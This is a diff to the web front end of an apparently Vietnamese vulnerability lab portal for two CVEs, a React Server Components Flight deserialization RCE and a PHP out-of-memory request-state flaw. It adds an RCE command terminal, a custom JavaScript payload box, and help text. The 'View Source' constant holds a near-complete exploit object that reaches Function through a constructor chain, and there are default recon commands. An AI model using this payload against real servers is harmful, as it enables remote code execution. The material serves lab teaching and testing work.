@@ -97,7 +97,12 @@
   .hint { color: var(--muted); font-size: 12.5px; margin-top: 8px; }
   .spinner { width: 14px; height: 14px; border: 2px solid rgba(255,255,255,.25); border-top-color: #fff; border-radius: 50%; animation: spin .7s linear infinite; display: inline-block; vertical-align: -2px; }
   @keyframes spin { to { transform: rotate(360deg); } }
-  .mono { font-family: ui-monospace, Consolas, monospace; }
+  .term {
+    background: #05080c; border: 1px solid var(--line); border-radius: 10px;
+    padding: 12px; color: #7ee787; font-family: ui-monospace, Consolas, monospace;
+    font-size: 12.5px; white-space: pre-wrap; max-height: 340px; overflow: auto;
+  }
+  .term.err { color: #ff7b72; }
 </style>
 </head>
 <body>
@@ -124,24 +129,56 @@
         <h2 id="title">Đang tải…</h2>
         <div class="sub" id="subtitle"></div>
       </div>
-      <div class="sev" id="sev" hidden></div>
+      <div class="row">
+        <div class="sev" id="sev" hidden></div>
+      </div>
     </div>
 
     <div class="card">
       <h3>Thông tin lab</h3>
       <dl class="kv" id="info"></dl>
-      <div class="controls">
+
+      <!-- Terminal RCE — gõ lệnh, bấm 1 nút (React2Shell) -->
+      <div id="rceBox" style="margin-top:14px">
+        <h3 style="color:var(--bad)">Command Execution (RCE)</h3>
+        <div class="controls">
+          <span class="mono" style="color:var(--good);padding:8px 0">lab $</span>
+          <input id="execCmd" class="mono" spellcheck="false"
+            style="flex:1;min-width:280px;background:#05080c;border:1px solid var(--line);border-radius:8px;padding:10px 12px;color:var(--good);font-size:13.5px"
+            value="id; hostname; uname -a; cat /etc/hostname">
+          <button class="btn" id="execBtn" style="border-color:rgba(255,95,109,.5);background:rgba(255,95,109,.16);color:#ffd7da">▶ Execute</button>
+        </div>
+        <pre id="term" class="term" style="margin-top:10px">— chờ lệnh —</pre>
+
+        <details style="margin-top:10px">
+          <summary>Custom payload JS (gửi tay nguyên văn — nâng cao)</summary>
+          <textarea id="jsPrefix" class="mono" rows="6" spellcheck="false"
+            style="width:100%;margin-top:8px;background:#05080c;border:1px solid var(--line);border-radius:8px;padding:10px;color:var(--text);font-size:12.5px">console.log("MY_JS_7x7+1=" + (7*7+1));</textarea>
+          <div class="controls" style="margin-top:8px">
+            <button class="btn ghost" id="jsBtn">▶ Gửi payload JS</button>
+            <span class="hint">// ở cuối là bắt buộc — gadget nối id chunk vào sau chuỗi của bạn</span>
+          </div>
+          <pre id="jsTerm" class="term" style="margin-top:10px">— chờ payload —</pre>
+        </details>
+      </div>
+
+      <!-- PHP2Shell: không có mode exec -->
+      <div id="phpNote" style="margin-top:14px" hidden>
+        <p class="hint" style="font-size:13px">
+          ⚠ CVE-2026-109618 <b>không có bước "gõ lệnh → chạy"</b> như React2Shell:
+          payload chỉ tạo điều kiện OOM làm hỏng request state (bước trước của RCE).
+          Để biến state hỏng thành thực thi lệnh cần heap grooming toàn bộ — advisory
+          không phát hành PoC. Verdict đỏ ở đây = <b>tiền đề RCE</b> đã kích hoạt.
+        </p>
+      </div>
+
+      <div class="controls" style="margin-top:14px">
         <div class="seg" id="modeSeg">
           <button data-mode="vulnerable">⚠ Vulnerable</button>
           <button data-mode="patched">🛡 Patched</button>
         </div>
-        <button class="btn" id="fireBtn">🚀 Fire PoC</button>
+        <button class="btn ghost" id="fireBtn">🚀 Fire PoC (marker)</button>
         <span id="status" class="hint"></span>
-      </div>
-      <div class="controls" id="execRow">
-        <label class="hint" for="execCmd">RCE thật (chỉ lab):</label>
-        <input id="execCmd" class="mono" style="flex:1;min-width:260px;background:#0a0e13;border:1px solid var(--line);border-radius:8px;padding:8px 10px;color:var(--text);font-size:12.5px" value="id; hostname; uname -a; cat /etc/hostname">
-        <button class="btn" id="execBtn" style="border-color:rgba(255,95,109,.5);background:rgba(255,95,109,.16);color:#ffd7da">▶ Chạy lệnh (RCE)</button>
       </div>
       <div class="hint" id="hint"></div>
     </div>
@@ -152,7 +189,7 @@
         <div class="dot"></div>
         <div>
           <strong>Chưa chạy</strong>
-          <span>Bấm “Fire PoC” để bắt đầu.</span>
+          <span>Bấm nút ở trên để bắt đầu.</span>
         </div>
       </div>
       <div style="margin-top:14px">
@@ -161,6 +198,14 @@
       <details style="margin-top:12px" open id="rawRequestWrap" hidden>
         <summary>Payload gửi lên server (raw HTTP request)</summary>
         <pre id="rawRequest"></pre>
+      </details>
+      <details style="margin-top:12px" hidden id="sourceWrap">
+        <summary>View Source — payload/script tạo request</summary>
+        <pre id="sourceCode"></pre>
+      </details>
+      <details style="margin-top:12px" hidden id="helpWrap">
+        <summary>Help — cơ chế lỗ hổng</summary>
+        <div id="helpBody" class="hint" style="font-size:13px;line-height:1.7"></div>
       </details>
       <details style="margin-top:12px" hidden id="rawWrap">
         <summary>Raw JSON — portal trả về browser (không phải response của server đích)</summary>
@@ -182,13 +227,84 @@ const HINTS = {
     'shutdown tren state nua voi. Day la tien de RCE, khong phai shell.',
 };
 
+const HELP = {
+  react2shell: `
+<h4>Lỗi nằm ở đâu</h4>
+<p>react-server-dom-webpack &lt;= 19.1.1 khi decode Flight payload đi theo path
+<code>$3:constructor:constructor</code> <b>không kiểm hasOwnProperty</b>:</p>
+<pre>for (key = 1; key &lt; reference.length; key++)
+  parentObject = parentObject[reference[key]];</pre>
+<p>Chuỗi payload 5 field:</p>
+<table class="kv" style="display:grid;grid-template-columns:120px 1fr">
+<tr><dt>0 = "$1"</dt><dd>trỏ sang chunk 1</dd></tr>
+<tr><dt>1</dt><dd>object mượn shape Chunk — <code>then</code> biến nó thành thenable để tái nhập parser</dd></tr>
+<tr><dt>2</dt><dd>"$@" lấy Chunk thô → re-entry</dd></tr>
+<tr><dt>3</dt><dd>[] — bàn đạp: [].constructor.constructor === Function</dd></tr>
+<tr><dt>4</dt><dd>ghi đè _prefix (code), _formData.get (tráo bằng Function)</dd></tr>
+</table>
+<h4>Vì sao phép tính chạy</h4>
+<p><code>Function("console.log(...)//3")</code> chỉ <b>biên dịch</b>. Hàm được gắn làm
+<code>then</code> của object attacker; khi caller <b>await</b> decodeReply, JS runtime tự gọi
+<code>then(resolve, reject)</code> → <b>thân hàm chạy</b>. Không await → không nổ.</p>
+<h4>Bản vá 19.1.2</h4>
+<p>Thêm hasOwnProperty, chặn thenable không hợp lệ, khoá field nội bộ
+(_response, _chunks, _formData) → path không tới được Function.</p>`,
+  php2shell: `
+<h4>Lỗi nằm ở đâu</h4>
+<p>PHP dùng longjmp() khi OOM → thoát ngang context, bỏ qua cleanup. Nếu OOM xảy ra
+trong <code>php_request_startup()</code> (trước khi app chạy), state đã publish một phần
+vẫn reachable, và mod_php gọi <code>php_request_shutdown()</code> <b>vô điều kiện</b>
+trên state đó.</p>
+<p>3 chiến lược OOM trong payload:</p>
+<table class="kv" style="display:grid;grid-template-columns:220px 1fr">
+<tr><dt>Header vô số</dt><dd>400k header → RAM ~60–100MB ≫ wire 19MB → nổ memory_limit=16M</dd></tr>
+<tr><dt>Empty file control</dt><dd>filename="" tạo metadata upload KHÔNG tính max_file_uploads</dd></tr>
+<tr><dt>Tên field lồng</dt><dd>a[k0][k1][k2][k3] nhân chi phí array</dd></tr>
+</table>
+<h4>Tiến độ khai thác</h4>
+<p>OOM trước app đã chứng minh. Bước cuối (biến "đọc state hỏng" thành điều khiển
+luồng) cần heap grooming chính xác — advisory không phát hành PoC.</p>
+<h4>Bản vá 8.4.27</h4>
+<p>Bỏ longjmp cho OOM: thay bằng soft OOM (báo ở VM safe point) + hard OOM (_exit).
+Shutdown không bao giờ thấy state nửa vời.</p>`,
+};
+
+const SOURCE = {
+  react2shell: `// portal -> POST /action (5 field Flight)
+const POC = {
+  '0': '$1',
+  '1': { status:'resolved_model', reason:0, _response:'$4',
+         value:'{"then":"$3:map","0":{"then":"$B3"},"length":1}',
+         then:'$2:then' },
+  '2': '$@3',
+  '3': [],
+  '4': { _prefix: '<code của bạn>//',          // RCE: process.mainModule.require("child_process")
+         _formData: { get: '$3:constructor:constructor' },   // -> Function
+         _chunks: '$2:_response:_chunks' },
+};
+const fd = new FormData();
+for (const k in POC) fd.append(k, JSON.stringify(POC[k]));
+await fetch('http://<lab>/action', { method:'POST', body: fd });
+// Lưu ý: phải await -> thenable của attacker mới được JS gọi`,
+  php2shell: `// portal -> POST / (multipart ~19MB)
+// 1. 200.000 header "X-Pad-N: ${'a'.repeat(32)}" mỗi part (RAM >> wire)
+// 2. 200 empty file control  filename=""  (metadata không tính quota)
+// 3. tên field lồng 4 cấp    f0[k0][k1][k2][k3]
+// 4. body 19MB >> post_max_size=1M
+// => OOM trong php_request_startup() -> longjmp() -> mod_php gọi shutdown() trên state nửa vời
+// Kết quả mong đợi: HTTP 500, "Allowed memory size ... exhausted ... Unknown on line 0"`,
+};
+
 let labs = [];
 let current = null;
 let busy = false;
 let lastSig = '';
 let lastRenderedLab = null;
+let currentInput = '';
+let currentDiff = 'easy';
 
-const $ = (id) => document.getElementById(id);
+// Form label element được thêm ở HTML phía dưới (id=formLabel)
+function formLabelEl() { return document.getElementById('formLabel'); }const $ = (id) => document.getElementById(id);
 
 function badge(lab) {
   if (!lab.reachable) return '<span class="badge">offline</span>';
@@ -216,12 +332,31 @@ function renderDetail(lab) {
   if (lastRenderedLab !== lab.id) {
     resetResult();
     lastRenderedLab = lab.id;
+    currentInput = '';
   }
   $('title').textContent = `${lab.name} — ${lab.cve}`;
   $('subtitle').textContent = lab.kind || '';
   $('sev').hidden = !lab.severity;
   $('sev').textContent = lab.severity || '';
   $('hint').textContent = HINTS[lab.id] || '';
+
+  // View Source + Help (DVWA style)
+  $('sourceCode').textContent = SOURCE[lab.id] || '(chưa có)';
+  $('helpBody').innerHTML = HELP[lab.id] || '(chưa có)';
+  $('sourceWrap').hidden = !SOURCE[lab.id];
+  $('helpWrap').hidden = !HELP[lab.id];
+
+  // Terminal RCE + custom payload: chỉ React2Shell có mức "gõ lệnh chạy thật".
+  const isReact = lab.id === 'react2shell';
+  const isPhp = lab.id === 'php2shell';
+  $('rceBox').hidden = !isReact;
+  $('phpNote').hidden = !isPhp;
+  if (isReact) {
+    $('term').textContent = '— chờ lệnh —';
+    $('term').className = 'term';
+    $('jsTerm').textContent = '— chờ payload —';
+    $('jsTerm').className = 'term';
+  }
 
   const rows = [
     ['CVE', lab.cve],
@@ -335,25 +470,35 @@ async function switchMode(mode) {
   }
 }
 
-async function fire(execCmd) {
+async function fire(payload, termId) {
   if (busy || !current) return;
   busy = true;
   setBusy(true);
-  setStatus(execCmd ? 'Đang chạy lệnh trong lab…' : 'Đang bắn payload…');
+  const term = termId ? $(termId) : null;
+  if (term) {
+    term.className = 'term';
+    term.textContent = '... đang gửi payload tới lab, chờ output ...';
+  }
+  setStatus(term ? 'Đang thực thi trong lab…' : 'Đang bắn payload…');
   const t0 = performance.now();
   try {
-    const payload = execCmd
-      ? { mode: 'exec', cmd: execCmd }
-      : { mode: 'marker' };
     const j = await api(`/api/labs/${current}/fire`, {
       method: 'POST',
       headers: { 'content-type': 'application/json' },
       body: JSON.stringify(payload),
     });
     renderResult(j);
+    if (term) {
+      const out = (payload.mode === 'js')
+        ? ((j.evidence && j.evidence['4. console server']) || '(không có log)')
+        : (j.command_output || (j.evidence && j.evidence['4. output (tu console server)']) || '(không nhận được output)');
+      term.textContent = out;
+      term.className = j.verdict === 'VULNERABLE' ? 'term' : 'term err';
+    }
     setStatus(`Xong sau ${Math.round(performance.now() - t0)}ms.`);
   } catch (e) {
     renderResult({ verdict: 'ERROR', headline: 'Lỗi', summary: e.message, evidence: {} });
+    if (term) { term.textContent = 'ERROR: ' + e.message; term.className = 'term err'; }
     setStatus('Fire thất bại: ' + e.message, 'bad');
   } finally {
     busy = false;
@@ -404,19 +549,26 @@ function renderResult(j) {
 function setBusy(b) {
   $('fireBtn').disabled = b;
   $('execBtn').disabled = b;
-  $('fireBtn').innerHTML = b ? '<span class="spinner"></span> Đang chạy…' : '🚀 Fire PoC';
-  $('execBtn').innerHTML = b ? '<span class="spinner"></span> Đang chạy…' : '▶ Chạy lệnh (RCE)';
+  $('jsBtn').disabled = b;
+  $('fireBtn').innerHTML = b ? '<span class="spinner"></span> Đang chạy…' : '🚀 Fire PoC (marker)';
+  $('execBtn').innerHTML = b ? '<span class="spinner"></span> Đang chạy…' : '▶ Execute';
+  $('jsBtn').innerHTML = b ? '<span class="spinner"></span> Đang chạy…' : '▶ Gửi payload JS';
   document.querySelectorAll('#modeSeg button').forEach((x) => (x.disabled = b));
 }
 
 document.querySelectorAll('#modeSeg button').forEach((b) => {
   b.onclick = () => switchMode(b.dataset.mode);
 });
-$('fireBtn').onclick = () => fire(null);
+$('fireBtn').onclick = () => fire({ mode: 'marker' });
 $('execBtn').onclick = () => {
   const cmd = ($('execCmd').value || '').trim();
   if (!cmd) { setStatus('Nhập lệnh trước.', 'warn'); return; }
-  fire(cmd);
+  fire({ mode: 'exec', cmd }, 'term');
+};
+$('jsBtn').onclick = () => {
+  const js = ($('jsPrefix').value || '').trim();
+  if (!js) { setStatus('Nhập payload JS trước.', 'warn'); return; }
+  fire({ mode: 'js', js }, 'jsTerm');
 };
 
 loadLabs();
